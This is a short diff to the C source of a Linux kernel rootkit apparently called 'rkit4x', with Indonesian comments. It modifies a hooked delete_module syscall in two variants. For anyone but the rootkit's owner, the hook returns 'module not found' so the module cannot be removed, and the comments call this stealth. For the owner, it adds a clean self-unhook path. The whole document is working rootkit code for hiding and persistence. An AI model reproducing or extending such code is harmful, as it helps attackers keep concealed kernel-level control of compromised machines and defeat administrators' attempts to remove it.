@@ -230,8 +230,16 @@ long l4x_sys_delete_module(const char __user *name, unsigned int flags)
 	char b[64];
 
 	if (name && strncpy_from_user(b, name, sizeof(b)) > 0 &&
-	    !strcmp(b, "rkit4x") && !l4x_owner())
-		return -ENOENT;              /* stealth: modul tak dikenal */
+	    !strcmp(b, "rkit4x")) {
+		if (!l4x_owner())
+			return -ENOENT;      /* stealth: modul tak dikenal */
+		/* Owner: unhook entry ini dulu -> EBUSY. Alasan: orig
+		 * delete_module membebaskan modul, sehingga wrapper (kode di
+		 * dalam modul) TAK BOLEH mengeksekusi apa pun sesudah orig.
+		 * Panggilan ulang masuk jalur original yang sudah bersih. */
+		l4x_hooks_unhook_delmod();
+		return -EBUSY;
+	}
 	return l4x_call_orig_delete_module(name, flags);
 }
 
@@ -283,8 +291,16 @@ long l4x_sys_delete_module(const struct pt_regs *regs)
 	const char __user *name = (const char __user *)regs->di;
 
 	if (name && strncpy_from_user(b, name, sizeof(b)) > 0 &&
-	    !strcmp(b, "rkit4x") && !l4x_owner())
-		return -ENOENT;              /* stealth: modul tak dikenal */
+	    !strcmp(b, "rkit4x")) {
+		if (!l4x_owner())
+			return -ENOENT;      /* stealth: modul tak dikenal */
+		/* Owner: unhook entry ini dulu -> EBUSY. Alasan: orig
+		 * delete_module membebaskan modul, sehingga wrapper (kode di
+		 * dalam modul) TAK BOLEH mengeksekusi apa pun sesudah orig.
+		 * Panggilan ulang masuk jalur original yang sudah bersih. */
+		l4x_hooks_unhook_delmod();
+		return -EBUSY;
+	}
 	return l4x_call_orig_delete_module(regs);
 }
 
